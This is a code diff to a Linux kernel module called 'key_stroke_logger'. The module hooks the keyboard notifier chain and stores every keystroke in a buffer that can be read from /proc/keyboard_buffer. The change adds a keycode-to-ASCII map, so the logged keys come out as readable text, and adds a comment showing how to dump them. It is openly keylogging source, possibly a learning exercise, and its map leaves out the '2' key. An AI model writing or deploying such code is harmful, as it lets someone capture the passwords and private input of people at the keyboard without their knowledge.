@@ -4,6 +4,7 @@
  *  rmmod key_stroke_logger     //to remove module
  *  sudo dmesg | tail  //to see kernel messages
  *  lsmod | grep key_stroke_logger  //to see if module is loaded
+ *  sudo  cat /proc/keyboard_buffer //to print out the logged keys
  */
 #include <linux/module.h>
 #include <linux/kernel.h>
@@ -13,11 +14,54 @@
 #include <linux/uaccess.h>
 #include <linux/keyboard.h>
 #include "circular_buffer.h"
+#include <linux/input-event-codes.h>
 
 #define PROC_NAME "keyboard_buffer"
 
 static C_BUFFER kb_buffer;
 static struct proc_dir_entry *proc_entry;
+
+//This keymap is needed since linux keystroke values is not the same as ASCII value
+static const char keymap[256] = {
+    [KEY_A] = 'a',
+    [KEY_B] = 'b',
+    [KEY_C] = 'c',
+    [KEY_D] = 'd',
+    [KEY_E] = 'e',
+    [KEY_F] = 'f',
+    [KEY_G] = 'g',
+    [KEY_H] = 'h',
+    [KEY_I] = 'i',
+    [KEY_J] = 'j',
+    [KEY_K] = 'k',
+    [KEY_L] = 'l',
+    [KEY_M] = 'm',
+    [KEY_N] = 'n',
+    [KEY_O] = 'o',
+    [KEY_P] = 'p',
+    [KEY_Q] = 'q',
+    [KEY_R] = 'r',
+    [KEY_S] = 's',
+    [KEY_T] = 't',
+    [KEY_U] = 'u',
+    [KEY_V] = 'v',
+    [KEY_W] = 'w',
+    [KEY_X] = 'x',
+    [KEY_Y] = 'y',
+    [KEY_Z] = 'z',
+    [KEY_SPACE] = ' ',
+    [KEY_1] = '1',
+    [KEY_3] = '3',
+	[KEY_4] = '4',
+	[KEY_5] = '5',
+	[KEY_6] = '6',
+	[KEY_7] = '7',
+	[KEY_8] = '8',
+	[KEY_9] = '9',
+	[KEY_0] = '0'
+
+};
+
 
 /* --- procfs read --- */
 static ssize_t proc_read(struct file *file, char __user *buf,
@@ -46,7 +90,11 @@ static int kb_notifier_cb(struct notifier_block *nb,
     struct keyboard_notifier_param *param = data;
 
     if (action == KBD_KEYCODE && param->down) {
-        cbuf_put(&kb_buffer, param->value); // upis u cirkularni bafer
+		char ch = keymap[param->value];
+
+		if (ch) {
+    		cbuf_put(&kb_buffer, ch);
+		}	
     }
     return NOTIFY_OK;
 }
